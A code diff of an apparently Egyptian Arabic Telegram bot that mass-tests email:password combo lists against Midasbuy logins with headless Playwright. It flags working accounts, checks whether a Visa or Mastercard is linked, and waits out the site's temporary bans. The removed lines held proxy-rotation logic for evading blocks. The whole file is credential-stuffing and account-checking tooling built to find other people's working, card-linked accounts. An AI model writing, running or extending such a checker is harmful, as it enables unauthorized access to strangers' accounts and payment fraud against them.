@@ -4,21 +4,13 @@
 import asyncio
 import io
 import os
-import random
 import re
 import shutil
 import sys
 import tempfile
 
-from telegram import InlineKeyboardButton, InlineKeyboardMarkup, Update
-from telegram.ext import (
-    Application,
-    CallbackQueryHandler,
-    CommandHandler,
-    ContextTypes,
-    MessageHandler,
-    filters,
-)
+from telegram import Update
+from telegram.ext import Application, CommandHandler, ContextTypes, MessageHandler, filters
 
 # ============================
 # الإعدادات
@@ -50,22 +42,16 @@ DELAY_BETWEEN_ACCOUNTS = 6
 MAX_ACCOUNTS_PER_CHECK = 5000
 BAN_PAUSE_SECONDS = 90
 
-# ملف البروكسيات الخارجي (يقبل بروكسي خارج الملف أو داخل ملف)
-PROXY_FILE = os.environ.get("PROXY_FILE", "proxies.txt")
-
 
 # ============================
 # سكربت الفحص
 # ============================
 
 WORKER_CODE = r'''
-import json
 import os
-import random
 import re
 import sys
 import time
-from urllib.parse import urlparse
 
 from playwright.sync_api import sync_playwright
 
@@ -73,109 +59,6 @@ LOGIN_URL = "https://www.midasbuy.com/midasbuy/eg/login#login"
 CARD_URL = "https://www.midasbuy.com/midasbuy/eg/usercenter?from=self#/cardmanage"
 DELAY_BETWEEN_ACCOUNTS = int(os.environ.get("CHECK_DELAY", "25"))
 BAN_PAUSE_SECONDS = int(os.environ.get("BAN_PAUSE", "90"))
-GOTO_TIMEOUT_MS = int(os.environ.get("GOTO_TIMEOUT_MS", "15000"))
-ALLOW_DIRECT_FALLBACK = os.environ.get("ALLOW_DIRECT_FALLBACK", "0") == "1"
-
-
-def sanitize_field(val):
-    return re.sub(r"[\r\n\t]+", " ", str(val or "")).strip()
-
-
-def parse_proxy_entry(raw_line):
-    line = (raw_line or "").strip()
-    if not line or line.startswith("#"):
-        return None
-    line = re.sub(
-        r"^(?:proxy|socks|http|https)\s*[:=]\s*",
-        lambda m: m.group(0) if "://" in line else "",
-        line,
-        flags=re.I,
-    )
-
-    scheme = None
-    rest = line
-    if "://" in line:
-        scheme, rest = line.split("://", 1)
-        scheme = scheme.strip().lower()
-    if scheme in ("socks", "socks5h"):
-        scheme = "socks5"
-    elif scheme == "socks4a":
-        scheme = "socks4"
-
-    username = None
-    password = None
-    host = None
-    port = None
-
-    if "@" in rest:
-        auth_part, host_part = rest.rsplit("@", 1)
-        if ":" in auth_part:
-            username, password = auth_part.split(":", 1)
-        if host_part.startswith("["):
-            m = re.match(r"^\[([^\]]+)\]:(\d+)$", host_part)
-            if m:
-                host, port = m.group(1), m.group(2)
-        else:
-            parts = host_part.split(":")
-            if len(parts) >= 2:
-                host, port = parts[0], parts[1]
-    else:
-        parts = rest.split(":")
-        if len(parts) == 4 and parts[1].isdigit():
-            host, port, username, password = parts
-        elif len(parts) == 4 and parts[3].isdigit():
-            username, password, host, port = parts
-        elif len(parts) == 2 and parts[1].isdigit():
-            host, port = parts
-        else:
-            try:
-                parsed = urlparse(line if "://" in line else f"http://{line}")
-                host = parsed.hostname
-                port = str(parsed.port) if parsed.port else None
-                username = parsed.username
-                password = parsed.password
-                if not scheme and parsed.scheme:
-                    scheme = parsed.scheme.lower()
-            except Exception:
-                return None
-
-    if not host or not port or not str(port).isdigit():
-        return None
-
-    scheme = scheme or "http"
-    server = f"{scheme}://{host}:{port}"
-    cfg = {"server": server}
-    if username:
-        cfg["username"] = username
-    if password:
-        cfg["password"] = password
-    return cfg
-
-
-def load_proxies():
-    proxies = []
-    env_json = os.environ.get("PROXIES_JSON", "").strip()
-    if env_json:
-        try:
-            arr = json.loads(env_json)
-            if isinstance(arr, list):
-                for item in arr:
-                    if isinstance(item, dict) and item.get("server"):
-                        proxies.append(item)
-                    elif isinstance(item, str):
-                        cfg = parse_proxy_entry(item)
-                        if cfg:
-                            proxies.append(cfg)
-        except Exception:
-            pass
-    proxy_file = os.environ.get("PROXY_FILE_PATH", "").strip()
-    if proxy_file and os.path.exists(proxy_file):
-        with open(proxy_file, encoding="utf-8-sig") as f:
-            for raw in f:
-                cfg = parse_proxy_entry(raw)
-                if cfg:
-                    proxies.append(cfg)
-    return proxies
 
 
 def read_accounts(path):
@@ -194,88 +77,31 @@ def read_accounts(path):
 
 def check_card_linked(page):
     try:
-        page.goto(CARD_URL, wait_until="domcontentloaded", timeout=GOTO_TIMEOUT_MS)
+        page.goto(CARD_URL, wait_until="domcontentloaded", timeout=45000)
         try:
             page.wait_for_load_state("networkidle", timeout=12000)
         except Exception:
-            time.sleep(4)
+            time.sleep(5)
 
-        texts = []
-        for _ in range(6):
-            texts = []
-            try:
-                texts.append(page.inner_text("body").lower())
-            except Exception:
-                pass
-            try:
-                texts.append(page.content().lower())
-            except Exception:
-                pass
-            for fr in page.frames:
-                try:
-                    texts.append(fr.inner_text("body").lower())
-                except Exception:
-                    pass
-                try:
-                    texts.append(fr.content().lower())
-                except Exception:
-                    pass
-            blob = "\n".join(texts)
-            if any(
-                k in blob
-                for k in (
-                    "visa",
-                    "mastercard",
-                    "master card",
-                    "card",
-                    "بطاقة",
-                    "فيزا",
-                    "ماستركارد",
-                    "••••",
-                    "****",
-                )
-            ):
-                break
-            time.sleep(1.5)
+        body = page.inner_text("body").lower()
 
-        blob = "\n".join(texts)
+        has_visa = "visa" in body
+        has_mc = "mastercard" in body
 
-        found = []
-        if "visa" in blob or "فيزا" in blob:
-            found.append("Visa")
-        if "mastercard" in blob or "master card" in blob or "ماستركارد" in blob:
-            found.append("Mastercard")
-        if "amex" in blob or "american express" in blob:
-            found.append("Amex")
-        if "discover" in blob:
-            found.append("Discover")
-        if "jcb" in blob:
-            found.append("JCB")
-        if "unionpay" in blob:
-            found.append("UnionPay")
-        if "mada" in blob or "مدى" in blob:
-            found.append("Mada")
-        if "meeza" in blob or "ميزة" in blob:
-            found.append("Meeza")
-
-        if found:
-            return "+".join(dict.fromkeys(found))
-
-        if re.search(
-            r"(?:card|بطاقة|payment|دفع).{0,80}(?:\*{4}|•{4}|\d{4})",
-            blob,
-            flags=re.S,
-        ):
-            return "بطاقة مرتبطة"
-
+        if has_visa and has_mc:
+            return "Visa+Mastercard"
+        if has_visa:
+            return "Visa"
+        if has_mc:
+            return "Mastercard"
         return "مفيش"
-    except Exception as e:
-        return f"خطأ ({type(e).__name__})"
+    except Exception:
+        return "خطأ"
 
 
 def check_account(page, email, password):
-    page.goto(LOGIN_URL, wait_until="domcontentloaded", timeout=GOTO_TIMEOUT_MS)
-    page.wait_for_selector("#loginUsername", timeout=GOTO_TIMEOUT_MS)
+    page.goto(LOGIN_URL, wait_until="domcontentloaded", timeout=60000)
+    page.wait_for_selector("#loginUsername", timeout=45000)
     page.fill("#loginUsername", email)
     page.fill("#loginPassword", password)
     page.click("#loginButton")
@@ -296,7 +122,7 @@ def check_account(page, email, password):
         except Exception:
             pass
         if "risk not allow" in body.lower():
-            return "محظور", "الموقع حظر المحاولة مؤقتاً (risk not allow)", ""
+            return "محظور", "الموقع حظر المحاولة مؤقتاً", ""
         tips = []
         for t in page.query_selector_all(".error-tips"):
             try:
@@ -320,99 +146,47 @@ def check_account(page, email, password):
     return "مش شغال", "مفيش رد واضح من الموقع في الوقت المحدد", ""
 
 
-def is_proxy_network_error(err):
-    msg = str(err).lower()
-    return any(
-        k in msg
-        for k in (
-            "err_timed_out",
-            "err_proxy_connection_failed",
-            "err_tunnel_connection_failed",
-            "err_socks_connection_failed",
-            "err_connection_reset",
-            "err_connection_refused",
-            "err_name_not_resolved",
-            "proxy_auth_failed",
-            "timeout",
-        )
-    )
-
-
-def try_in_fresh_context(pw, launch_args, email, password, proxies):
-    if proxies:
-        candidates = list(proxies)
-        random.shuffle(candidates)
-        if ALLOW_DIRECT_FALLBACK:
-            candidates.append(None)
-    else:
-        candidates = [None]
-
-    last_err = None
-    for chosen_proxy in candidates:
-        browser = None
+def try_in_fresh_context(browser, email, password):
+    ctx = browser.new_context(locale="ar-EG")
+    page = ctx.new_page()
+    page.set_default_timeout(60000)
+    try:
+        return check_account(page, email, password)
+    finally:
         try:
-            browser = pw.chromium.launch(
-                headless=True,
-                args=launch_args,
-                proxy=chosen_proxy,
-            )
-            ctx = browser.new_context(locale="ar-EG")
-            page = ctx.new_page()
-            page.set_default_timeout(GOTO_TIMEOUT_MS)
-            try:
-                return check_account(page, email, password)
-            finally:
-                try:
-                    ctx.close()
-                except Exception:
-                    pass
-        except Exception as e:
-            last_err = e
-            print(f"PROXY_ERR\t{chosen_proxy}\t{e}", flush=True)
-            if chosen_proxy is not None and is_proxy_network_error(e):
-                continue
-            raise
-        finally:
-            if browser is not None:
-                try:
-                    browser.close()
-                except Exception:
-                    pass
-
-    raise RuntimeError(f"كل البروكسيات فشلت في الوصول لـ Midasbuy: {last_err}")
+            ctx.close()
+        except Exception:
+            pass
 
 
 def main():
     accounts_path, results_path = sys.argv[1], sys.argv[2]
     accounts = read_accounts(accounts_path)
-    proxies = load_proxies()
 
     launch_args = ["--no-sandbox"] if os.name != "nt" else []
     results = []
     with sync_playwright() as pw:
+        browser = pw.chromium.launch(headless=True, args=launch_args)
         for i, (email, password) in enumerate(accounts, 1):
             print(f"TRY\t{email}", flush=True)
             try:
-                status, note, uc = try_in_fresh_context(pw, launch_args, email, password, proxies)
+                status, note, uc = try_in_fresh_context(browser, email, password)
             except Exception as e:
-                err_txt = sanitize_field(str(e))[:180]
-                status, note, uc = "مش شغال", f"خطأ أثناء التجربة: {type(e).__name__}: {err_txt}", ""
+                status, note, uc = "مش شغال", f"خطأ أثناء التجربة: {type(e).__name__}", ""
             if status == "محظور":
                 print("PAUSE\tالموقع حظر مؤقتاً، استراحة وبعدين إعادة محاولة", flush=True)
                 time.sleep(BAN_PAUSE_SECONDS)
                 try:
-                    status, note, uc = try_in_fresh_context(pw, launch_args, email, password, proxies)
+                    status, note, uc = try_in_fresh_context(browser, email, password)
                 except Exception as e:
-                    err_txt = sanitize_field(str(e))[:180]
-                    status, note, uc = "مش شغال", f"خطأ أثناء التجربة: {type(e).__name__}: {err_txt}", ""
+                    status, note, uc = "مش شغال", f"خطأ أثناء التجربة: {type(e).__name__}", ""
                 if status == "محظور":
                     status, note = "مش شغال", "الموقع حظر المحاولة مؤقتاً"
-            note = sanitize_field(note)
-            uc = sanitize_field(uc)
             results.append((email, status, note, uc))
             print(f"RES\t{status}\t{email}\t{note}\t{uc}", flush=True)
             if i < len(accounts):
                 time.sleep(DELAY_BETWEEN_ACCOUNTS)
+        browser.close()
 
     with open(results_path, "w", encoding="utf-8") as f:
         for e, s, n, u in results:
@@ -430,116 +204,6 @@ if __name__ == "__main__":
 
 job_queue = None
 busy = {"active": False}
-WAITING_PROXY_USERS = set()
-GLOBAL_PROXIES = []
-
-
-def parse_proxy_line(raw_line):
-    line = (raw_line or "").strip()
-    if not line or line.startswith("#"):
-        return None
-    scheme = None
-    rest = line
-    if "://" in line:
-        scheme, rest = line.split("://", 1)
-        scheme = scheme.strip().lower()
-    if scheme in ("socks", "socks5h"):
-        scheme = "socks5"
-    elif scheme == "socks4a":
-        scheme = "socks4"
-
-    username = None
-    password = None
-    host = None
-    port = None
-
-    if "@" in rest:
-        auth_part, host_part = rest.rsplit("@", 1)
-        if ":" in auth_part:
-            username, password = auth_part.split(":", 1)
-        if host_part.startswith("["):
-            m = re.match(r"^\[([^\]]+)\]:(\d+)$", host_part)
-            if m:
-                host, port = m.group(1), m.group(2)
-        else:
-            parts = host_part.split(":")
-            if len(parts) >= 2:
-                host, port = parts[0], parts[1]
-    else:
-        parts = rest.split(":")
-        if len(parts) == 4 and parts[1].isdigit():
-            host, port, username, password = parts
-        elif len(parts) == 4 and parts[3].isdigit():
-            username, password, host, port = parts
-        elif len(parts) == 2 and parts[1].isdigit():
-            host, port = parts
-        else:
-            return None
-
-    if not host or not port or not str(port).isdigit():
-        return None
-    scheme = scheme or "http"
-    cfg = {"server": f"{scheme}://{host}:{port}"}
-    if username:
-        cfg["username"] = username
-    if password:
-        cfg["password"] = password
-    return cfg
-
-
-def parse_proxies_text(text):
-    parsed = []
-    skipped = 0
-    for raw in (text or "").splitlines():
-        cfg = parse_proxy_line(raw)
-        if cfg:
-            parsed.append(cfg)
-        elif raw.strip() and not raw.strip().startswith("#"):
-            skipped += 1
-    return parsed, skipped
-
-
-def save_proxies_to_file(proxies):
-    try:
-        parent = os.path.dirname(PROXY_FILE)
-        if parent:
-            os.makedirs(parent, exist_ok=True)
-        lines = []
-        for p in proxies:
-            server = p["server"]
-            if p.get("username") and p.get("password"):
-                scheme, hostport = server.split("://", 1)
-                lines.append(f"{scheme}://{p['username']}:{p['password']}@{hostport}")
-            else:
-                lines.append(server)
-        with open(PROXY_FILE, "w", encoding="utf-8") as f:
-            f.write("\n".join(lines) + ("\n" if lines else ""))
-    except Exception as e:
-        print(f"[PROXY_SAVE_ERROR] {e}", flush=True)
-
-
-def load_initial_proxies():
-    global GLOBAL_PROXIES
-    if os.path.exists(PROXY_FILE):
-        try:
-            with open(PROXY_FILE, encoding="utf-8-sig") as f:
-                loaded, _ = parse_proxies_text(f.read())
-                if loaded:
-                    GLOBAL_PROXIES = loaded
-        except Exception as e:
-            print(f"[PROXY_LOAD_ERROR] {e}", flush=True)
-
-
-def looks_like_proxy_batch(text):
-    lines = [
-        ln.strip()
-        for ln in (text or "").splitlines()
-        if ln.strip() and not ln.strip().startswith("#")
-    ]
-    if not lines:
-        return False
-    valid = sum(1 for ln in lines if parse_proxy_line(ln) is not None)
-    return valid > 0 and valid >= len(lines) * 0.6
 
 
 def parse_accounts(text):
@@ -564,31 +228,14 @@ def build_source_bytes(accounts, source_file=None):
     return content.encode("utf-8")
 
 
-def format_card_status(card=""):
-    c = (card or "").strip()
-    if not c or c == "مفيش":
-        return "💳 بدون بطاقة"
-    if c.startswith("خطأ"):
-        return f"⚠️ {c}"
-    return f"💳 {c} 🔥"
-
-
 def format_hit_line(email, password, card="", uc=""):
     combo = f"{email}:{password}" if password else email
-    extras = [format_card_status(card)]
-    if uc:
-        extras.append(f"UC: {uc}")
-    return combo + " | " + " | ".join(extras)
-
-
-def format_reasons_summary(reasons: dict, limit: int = 6):
-    if not reasons:
-        return ""
-    sorted_items = sorted(reasons.items(), key=lambda x: x[1], reverse=True)[:limit]
-    lines = ["📌 أسباب الأخطاء:"]
-    for reason, count in sorted_items:
-        lines.append(f"• {reason}: {count}")
-    return "\n".join(lines)
+    extras = []
+    if card and card not in ("مفيش", "خطأ"):
+        extras.append("بطاقة 🔥")
+    if extras:
+        combo += " | " + " | ".join(extras)
+    return combo
 
 
 def get_target_admins(user_id):
@@ -677,12 +324,6 @@ def is_allowed(uid):
     return OPEN_TO_ALL_USERS or uid in ADMIN_IDS
 
 
-def proxy_keyboard():
-    return InlineKeyboardMarkup(
-        [[InlineKeyboardButton("🌐 إضافة بروكسي", callback_data="add_proxy")]]
-    )
-
-
 async def cmd_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not is_allowed(update.effective_user.id):
         await update.message.reply_text("البوت ده خاص. مش مسموح لك تستخدمه.")
@@ -692,31 +333,8 @@ async def cmd_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
         "⚡🔹 المميزات:\n\n"
         "• سرعة فائقة و كفائه الفحص 🚀\n\n"
         "• فحص اكثر من حسابين في نفس الوقت 🛡️\n\n"
-        "• استقرار تام ويعمل على مدار الساعة ⏱️\n\n"
-        f"🌐 البروكسيات الحالية: {len(GLOBAL_PROXIES)}",
-        reply_markup=proxy_keyboard(),
+        "• استقرار تام ويعمل على مدار الساعة ⏱️"
     )
-
-
-async def on_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query
-    if not query:
-        return
-    uid = query.from_user.id
-    if not is_allowed(uid):
-        await query.answer("البوت ده خاص.", show_alert=True)
-        return
-    if query.data == "add_proxy":
-        WAITING_PROXY_USERS.add(uid)
-        await query.answer()
-        await query.message.reply_text(
-            "ابعت البروكسيات دلوقتي (رسالة نصية أو ملف .txt).\n"
-            "يدعم جميع الأنواع والصيغ:\n"
-            "• ip:port\n"
-            "• user:pass@ip:port\n"
-            "• ip:port:user:pass\n"
-            "• http:// / https:// / socks4:// / socks5://"
-        )
 
 
 async def read_worker(proc, state, refresh, error_tail, on_hit=None):
@@ -732,12 +350,11 @@ async def read_worker(proc, state, refresh, error_tail, on_hit=None):
             continue
         if cols[0] == "RES" and len(cols) > 2:
             state["done"] += 1
-            email = cols[2]
-            note = cols[3] if len(cols) > 3 else ""
-            uc = cols[4] if len(cols) > 4 else ""
             if cols[1] == "شغال":
                 state["hits"] += 1
-                card = note
+                email = cols[2]
+                card = cols[3] if len(cols) > 3 else ""
+                uc = cols[4] if len(cols) > 4 else ""
                 if card:
                     state["card"][email] = card
                 if uc:
@@ -749,9 +366,6 @@ async def read_worker(proc, state, refresh, error_tail, on_hit=None):
                     await on_hit(hit_line)
             else:
                 state["bad"] += 1
-                reason = note or "سبب غير محدد"
-                state["reasons"][reason] = state["reasons"].get(reason, 0) + 1
-                state["bad_records"].append((email, cols[1], reason))
             await refresh()
         else:
             error_tail.append(line)
@@ -768,7 +382,6 @@ async def run_check(
     source_filename=None,
     user_display_name=None,
     username=None,
-    proxies=None,
 ):
     total = len(accounts)
     start = f"بدأ الفحص ⚡ {total} حساب."
@@ -798,8 +411,6 @@ async def run_check(
         "card": {},
         "pwd_map": pwd_map,
         "hit_lines": [],
-        "reasons": {},
-        "bad_records": [],
     }
 
     def render(paused=False):
@@ -808,11 +419,7 @@ async def run_check(
             if paused
             else f"⏳ بيفحص... ({state['done']}/{total})"
         )
-        msg = f"{head}\n✅ شغال: {state['hits']} | ❌ مش شغال: {state['bad']}"
-        reasons_txt = format_reasons_summary(state["reasons"], limit=4)
-        if reasons_txt:
-            msg += f"\n{reasons_txt}"
-        return msg
+        return f"{head}\n✅ شغال: {state['hits']} | ❌ مش شغال: {state['bad']}"
 
     status_msg = await bot.send_message(chat_id, render())
 
@@ -838,24 +445,10 @@ async def run_check(
         with open(worker_path, "w", encoding="utf-8") as f:
             f.write(WORKER_CODE)
 
-        active_proxies = proxies if proxies is not None else GLOBAL_PROXIES
-        proxy_file_in_tmp = os.path.join(tmpdir, "proxies.txt")
-        if active_proxies:
-            with open(proxy_file_in_tmp, "w", encoding="utf-8") as pf:
-                for p in active_proxies:
-                    server = p["server"]
-                    if p.get("username") and p.get("password"):
-                        scheme, hostport = server.split("://", 1)
-                        pf.write(f"{scheme}://{p['username']}:{p['password']}@{hostport}\n")
-                    else:
-                        pf.write(f"{server}\n")
-
         env = dict(os.environ)
         env["PYTHONUNBUFFERED"] = "1"
         env["CHECK_DELAY"] = str(DELAY_BETWEEN_ACCOUNTS)
         env["BAN_PAUSE"] = str(BAN_PAUSE_SECONDS)
-        if active_proxies:
-            env["PROXY_FILE_PATH"] = proxy_file_in_tmp
 
         procs = []
         readers = []
@@ -898,8 +491,6 @@ async def run_check(
                             cols = raw_line.rstrip("\n").split("\t")
                             if len(cols) > 1 and cols[1] == "شغال":
                                 hits_emails.add(cols[0])
-                                if len(cols) > 2 and cols[0] not in state["card"]:
-                                    state["card"][cols[0]] = cols[2]
                 except FileNotFoundError:
                     ok = False
 
@@ -913,16 +504,11 @@ async def run_check(
             )
             return
 
-        final_summary = (
-            f"✅ خلص الفحص ({total}/{total})\n"
-            f"شغال: {state['hits']} | مش شغال: {state['bad']}"
-        )
-        reasons_txt = format_reasons_summary(state["reasons"], limit=8)
-        if reasons_txt:
-            final_summary += f"\n{reasons_txt}"
-
         try:
-            await status_msg.edit_text(final_summary)
+            await status_msg.edit_text(
+                f"✅ خلص الفحص ({total}/{total})\n"
+                f"شغال: {state['hits']} | مش شغال: {state['bad']}"
+            )
         except Exception:
             pass
 
@@ -980,7 +566,6 @@ async def dispatcher(app):
             source_filename,
             user_display_name,
             username,
-            proxies,
         ) = await job_queue.get()
         busy["active"] = True
         try:
@@ -994,7 +579,6 @@ async def dispatcher(app):
                 source_filename,
                 user_display_name,
                 username,
-                proxies=proxies,
             )
         except Exception:
             try:
@@ -1006,20 +590,6 @@ async def dispatcher(app):
         finally:
             busy["active"] = False
             job_queue.task_done()
-
-
-async def apply_proxy_input(update: Update, text: str):
-    global GLOBAL_PROXIES
-    parsed, skipped = parse_proxies_text(text)
-    if not parsed:
-        await update.message.reply_text("مفيش بروكسيات صالحة في اللي بعته.")
-        return
-    GLOBAL_PROXIES = parsed
-    save_proxies_to_file(GLOBAL_PROXIES)
-    msg = f"تم حفظ {len(GLOBAL_PROXIES)} بروكسي ✅ هيتم اختيار بروكسي عشوائي لكل حساب."
-    if skipped:
-        msg += f" (تم تجاهل {skipped} سطر غير صالح)"
-    await update.message.reply_text(msg)
 
 
 async def handle_accounts(
@@ -1039,7 +609,6 @@ async def handle_accounts(
         )
         return
     user = update.effective_user
-    proxies_snapshot = list(GLOBAL_PROXIES)
     await job_queue.put(
         (
             update.effective_chat.id,
@@ -1050,7 +619,6 @@ async def handle_accounts(
             source_filename,
             user.full_name,
             user.username,
-            proxies_snapshot,
         )
     )
     pos = job_queue.qsize() if busy["active"] else max(0, job_queue.qsize() - 1)
@@ -1059,24 +627,14 @@ async def handle_accounts(
 
 
 async def on_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
-    if not is_allowed(uid):
+    if not is_allowed(update.effective_user.id):
         await update.message.reply_text("البوت ده خاص. مش مسموح لك تستخدمه.")
         return
-    text = update.message.text or ""
-    if uid in WAITING_PROXY_USERS:
-        WAITING_PROXY_USERS.discard(uid)
-        await apply_proxy_input(update, text)
-        return
-    if looks_like_proxy_batch(text):
-        await apply_proxy_input(update, text)
-        return
-    await handle_accounts(update, context, text)
+    await handle_accounts(update, context, update.message.text or "")
 
 
 async def on_document(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
-    if not is_allowed(uid):
+    if not is_allowed(update.effective_user.id):
         await update.message.reply_text("البوت ده خاص. مش مسموح لك تستخدمه.")
         return
     doc = update.message.document
@@ -1091,11 +649,6 @@ async def on_document(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await update.message.reply_text(
             "مش قادر أقرأ الملف، لازم يكون ملف نصي txt بترميز UTF-8."
         )
-        return
-    name_low = doc.file_name.lower()
-    if uid in WAITING_PROXY_USERS or "proxy" in name_low or "proxies" in name_low:
-        WAITING_PROXY_USERS.discard(uid)
-        await apply_proxy_input(update, text)
         return
     await handle_accounts(
         update,
@@ -1117,7 +670,6 @@ async def error_handler(update: object, context: ContextTypes.DEFAULT_TYPE):
 
 async def post_init(app):
     global job_queue
-    load_initial_proxies()
     job_queue = asyncio.Queue()
     asyncio.create_task(dispatcher(app))
 
@@ -1129,7 +681,6 @@ def main():
         )
     app = Application.builder().token(BOT_TOKEN).post_init(post_init).build()
     app.add_handler(CommandHandler("start", cmd_start))
-    app.add_handler(CallbackQueryHandler(on_callback))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, on_text))
     app.add_handler(MessageHandler(filters.Document.ALL, on_document))
     app.add_error_handler(error_handler)
